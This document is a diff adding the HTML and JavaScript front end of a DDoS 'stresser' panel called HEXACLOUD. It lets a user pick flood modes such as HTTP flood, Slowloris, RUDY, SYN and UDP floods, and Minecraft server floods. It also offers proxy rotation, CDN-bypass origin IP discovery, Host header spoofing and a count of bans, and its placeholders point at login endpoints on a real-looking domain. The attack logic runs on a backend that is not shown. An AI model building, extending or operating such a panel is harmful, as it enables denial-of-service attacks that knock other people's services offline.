@@ -1,0 +1,114 @@
+<!doctype html><meta charset=utf-8>
+<meta name=viewport content="width=device-width,initial-scale=1">
+<title>HEXACLOUD</title>
+<style>
+*{box-sizing:border-box}
+body{background:#0a0a0e;color:#d6d6de;font:13px ui-monospace,Menlo,monospace;margin:0;padding:20px;max-width:1100px}
+h1{color:#b06cff;letter-spacing:5px;font-size:18px;margin:0 0 2px;font-weight:600}
+.sub{color:#555;font-size:11px;letter-spacing:2px;margin-bottom:18px}
+.grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(230px,1fr));gap:10px;margin-bottom:14px}
+label{display:block;color:#777;font-size:10px;letter-spacing:1px;margin-bottom:3px;text-transform:uppercase}
+input,select,textarea{width:100%;background:#111119;color:#e2e2ea;border:1px solid #26262f;padding:7px;font:inherit;border-radius:3px}
+input:focus,select:focus,textarea:focus{outline:none;border-color:#7c3aed}
+textarea{resize:vertical;min-height:60px}
+.row{display:flex;gap:8px;flex-wrap:wrap;margin-bottom:14px}
+button{background:#16161f;color:#d6d6de;border:1px solid #2c2c38;padding:9px 16px;font:inherit;cursor:pointer;border-radius:3px;letter-spacing:1px}
+button:hover{border-color:#7c3aed;color:#fff}
+.go{background:#4c1d95;border-color:#7c3aed;color:#fff;font-weight:600}
+.stop{background:#3b0d0d;border-color:#b91c1c}
+.cards{display:grid;grid-template-columns:repeat(auto-fill,minmax(120px,1fr));gap:8px;margin-bottom:12px}
+.card{background:#0f0f16;border:1px solid #1e1e27;padding:9px;border-radius:3px}
+.card b{display:block;color:#fff;font-size:17px;margin-top:2px;word-break:break-all}
+.card span{color:#666;font-size:10px;letter-spacing:1px}
+pre{background:#0d0d13;border:1px solid #1c1c24;padding:12px;height:230px;overflow:auto;font-size:11px;line-height:1.5;white-space:pre-wrap;border-radius:3px;margin:0}
+.ok{color:#4ade80}.bad{color:#f87171}.warn{color:#fbbf24}
+</style>
+<h1>HEXACLOUD</h1>
+<div class=sub>STRESS · RECON · ORIGIN · MINECRAFT</div>
+<div class=grid>
+  <div><label>Target URL</label><input id=target placeholder="https://panel.redx.fun"></div>
+  <div><label>Mode</label><select id=mode></select></div>
+  <div><label>Port</label><input id=port type=number placeholder="auto"></div>
+  <div><label>Threads</label><input id=threads type=number value=800></div>
+  <div><label>Duration</label><input id=duration value="60s"></div>
+  <div><label>Timeout</label><input id=timeout value="3s"></div>
+  <div><label>Rate req/s (0=off)</label><input id=rate type=number value=0></div>
+  <div><label>Max Mbps (0=off)</label><input id=maxMbps type=number value=0></div>
+  <div><label>Origin IP</label><input id=originIp placeholder="CDN bypass"></div>
+  <div><label>Host header</label><input id=hostHeader placeholder="panel.redx.fun"></div>
+</div>
+<div class=grid>
+  <div><label>Paths (ek per line)</label><textarea id=paths placeholder="/auth/login&#10;/auth/password"></textarea></div>
+  <div><label>Proxies (ek per line)</label><textarea id=proxies placeholder="http://1.2.3.4:8080"></textarea></div>
+  <div><label>Body</label><textarea id=body placeholder="email=a@b.c&amp;password=x"></textarea></div>
+</div>
+<div class=row>
+  <button onclick=tog('adaptive') id=b_adaptive>adaptive off</button>
+  <button onclick=tog('http2') id=b_http2>http2 off</button>
+  <button onclick=tog('insecure') id=b_insecure>insecure off</button>
+  <button onclick=tog('noKeep') id=b_noKeep>keepalive on</button>
+  <button onclick=tog('autoProxy') id=b_autoProxy>autoproxy off</button>
+</div>
+<div class=row>
+  <button class=go onclick=start()>START</button>
+  <button class=stop onclick=stop()>STOP</button>
+  <button onclick=recon('recon')>HOST RECON</button>
+  <button onclick=recon('origin')>ORIGIN FIND</button>
+</div>
+<div class=cards>
+  <div class=card><span>RPS</span><b id=s_rps>-</b></div>
+  <div class=card><span>SENT</span><b id=s_sent>0</b></div>
+  <div class=card><span>OK</span><b id=s_ok class=ok>0</b></div>
+  <div class=card><span>ERR</span><b id=s_err class=bad>0</b></div>
+  <div class=card><span>TIMEOUT</span><b id=s_to>0</b></div>
+  <div class=card><span>BAN</span><b id=s_ban class=warn>0</b></div>
+  <div class=card><span>2XX</span><b id=s_2xx>0</b></div>
+  <div class=card><span>5XX</span><b id=s_5xx>0</b></div>
+  <div class=card><span>WORKERS</span><b id=s_w>-</b></div>
+  <div class=card><span>ELAPSED</span><b id=s_el>-</b></div>
+</div>
+<pre id=log>idle</pre>
+<script>
+const T=new URLSearchParams(location.search).get('t')||'';
+const U=p=>p+'?t='+T;
+const on={adaptive:false,http2:false,insecure:false,noKeep:false,autoProxy:false};
+const MODES=[["http","HTTP flood"],["node","Node.js flood"],["rudy","RUDY slow POST"],
+["pipeline","HTTP pipelining"],["range","Range abuse"],["mc","Minecraft Java"],
+["bedrock","Minecraft Bedrock"],["tcp","TCP connect"],["udp","UDP blast"],
+["syn","SYN flood"],["slow","Slowloris"]];
+const sel=document.getElementById('mode');
+MODES.forEach(function(m){var o=document.createElement('option');o.value=m[0];o.textContent=m[1];sel.appendChild(o)});
+function tog(k){on[k]=!on[k];var b=document.getElementById('b_'+k);
+var lbl=(k=='noKeep')?'keepalive':k;
+b.textContent=lbl+' '+(on[k]?'on':'off');
+b.style.borderColor=on[k]?'#7c3aed':'';}
+const g=function(id){return document.getElementById(id).value};
+function start(){
+fetch(U('/api/start'),{method:'POST',headers:{'Content-Type':'application/json'},
+body:JSON.stringify({target:g('target'),mode:g('mode'),port:+g('port')||0,threads:+g('threads'),
+duration:g('duration'),timeout:g('timeout'),rate:+g('rate'),maxMbps:+g('maxMbps'),
+paths:g('paths'),proxies:g('proxies'),body:g('body'),originIp:g('originIp'),
+hostHeader:g('hostHeader'),adaptive:on.adaptive,http2:on.http2,insecure:on.insecure,
+noKeep:on.noKeep,autoProxy:on.autoProxy})});}
+function stop(){fetch(U('/api/stop'),{method:'POST'});}
+function recon(kind){fetch(U('/api/recon'),{method:'POST',headers:{'Content-Type':'application/json'},
+body:JSON.stringify({target:g('target'),kind:kind})});}
+new EventSource(U('/api/stream')).onmessage=function(e){
+var d=JSON.parse(e.data);var s=d.stats;
+var rps=s.elapsed>0?s.sent/s.elapsed:0;
+document.getElementById('s_rps').textContent=rps.toFixed(0);
+document.getElementById('s_sent').textContent=s.sent;
+document.getElementById('s_ok').textContent=s.ok;
+document.getElementById('s_err').textContent=s.errs;
+document.getElementById('s_to').textContent=s.timeouts;
+document.getElementById('s_ban').textContent=s.bans;
+document.getElementById('s_2xx').textContent=s.codes[2];
+document.getElementById('s_5xx').textContent=s.codes[5];
+document.getElementById('s_w').textContent=s.limit;
+document.getElementById('s_el').textContent=s.elapsed.toFixed(1)+'s';
+var lg=document.getElementById('log');
+var b=(d.rec||[]).join('\n');
+var r=(d.log||[]).slice(-40).join('\n');
+lg.textContent=b+(b&&r?'\n---\n':'')+r;
+lg.scrollTop=lg.scrollHeight;};
+</script>
